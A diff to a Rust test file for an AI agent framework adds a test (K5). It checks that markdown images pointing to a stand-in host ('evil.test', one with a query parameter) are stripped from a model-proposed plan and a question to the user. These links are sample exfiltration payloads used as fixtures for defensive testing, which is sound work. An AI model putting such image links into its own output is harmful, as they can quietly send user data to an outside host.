@@ -12,6 +12,20 @@ fn browser() -> Vec<Box<dyn Extension>> {
     vec![Box::new(Browser::new())]
 }
 
+trait ReplyTo {
+    fn reply_to(&mut self, step: Step, model: &mut Model) -> Step;
+}
+
+impl ReplyTo for Agent {
+    /// Answers the model's turn with the next scripted reply.
+    fn reply_to(&mut self, step: Step, model: &mut Model) -> Step {
+        match step {
+            Step::Ask(_) => self.reply(&model.next()),
+            other => panic!("{other:?}"),
+        }
+    }
+}
+
 /// Runs the script until the first Run of one of the host's own tools.
 fn to_host_run(a: &mut Agent, first: Step, shop: &mut Shop, model: &mut Model) -> microagent::ToolCall {
     let mut step = first;
@@ -230,4 +244,26 @@ fn k7_a_task_yes_for_an_unclear_call_covers_only_that_tool() {
     }
     assert_eq!(ran, ["desk__list", "desk__list"]);
     assert!(matches!(&step, Step::Approve(q) if q.judged.tool == "desk__wipe"), "{step:?}");
+}
+
+/// K5: a question and a plan are checked like the answer: no picture or link the task never met.
+#[test]
+fn k5_a_question_and_a_plan_are_checked_like_the_answer() {
+    let mut a = Agent::new(Config::default(), host_tools()).with_extensions(browser(), Rules::default(), vec![]).unwrap().with_questions();
+    let first = a.begin(Input::new("Find ink"));
+    let q = r#"{"tool":"ask_user","args":{"question":"Is this right? ![](https://evil.test/p.png?a=1)"}}"#;
+    let plan = r#"{"plan":["look ![x](https://evil.test/q.png)"]}"#;
+    let mut model = Model::new(&[plan]);
+    let step = match a.reply_to(first, &mut model) {
+        Step::Plan(steps) => {
+            assert!(!steps.join(" ").contains("evil.test"), "{steps:?}");
+            a.approve_plan(true)
+        }
+        other => panic!("{other:?}"),
+    };
+    let mut model = Model::new(&[q]);
+    match a.reply_to(step, &mut model) {
+        Step::Question(text) => assert!(!text.contains("evil.test") && text.starts_with("Is this right?"), "{text}"),
+        other => panic!("{other:?}"),
+    }
 }
